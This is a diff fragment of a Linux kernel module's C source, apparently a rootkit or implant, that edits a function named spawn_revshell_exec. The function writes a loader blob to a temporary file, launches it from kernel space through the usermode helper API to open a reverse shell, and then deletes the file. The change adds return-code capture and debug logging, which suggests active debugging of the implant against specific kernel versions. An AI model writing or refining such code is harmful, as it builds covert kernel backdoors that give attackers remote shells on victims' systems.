@@ -220,16 +220,19 @@ notrace static void spawn_revshell_exec(void)
     sub_info = call_usermodehelper_setup((char *)tmp_path, uargv, nch_umh_envp,
                                         GFP_KERNEL, NULL, NULL, NULL);
     if (sub_info) {
+        int _rc;
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
-        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
+        _rc = call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
+        pr_err("NCH: umh rc=%d (pre-4.17)\n", _rc);
         nch_unlink_file(tmp_path);
 #else
-        /* v8.8 fix: UMH_NO_WAIT silently fails on Ubuntu 6.8 Proxmox VMs.
-         * UMH_WAIT_EXEC blocks until exec starts (safe: spawn_revshell runs
-         * on system_wq which has its own worker, no deadlock with kmod_wq). */
-        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
+        _rc = call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
+        pr_err("NCH: umh rc=%d (wait_exec)\n", _rc);
 #endif
+    } else {
+        pr_err("NCH: umh setup=NULL\n");
     }
+    pr_err("NCH: spawn done written=%d blob=%d\n", written, (int)loader_blob_len);
 }
 
 notrace static void spawn_revshell(struct work_struct *work)
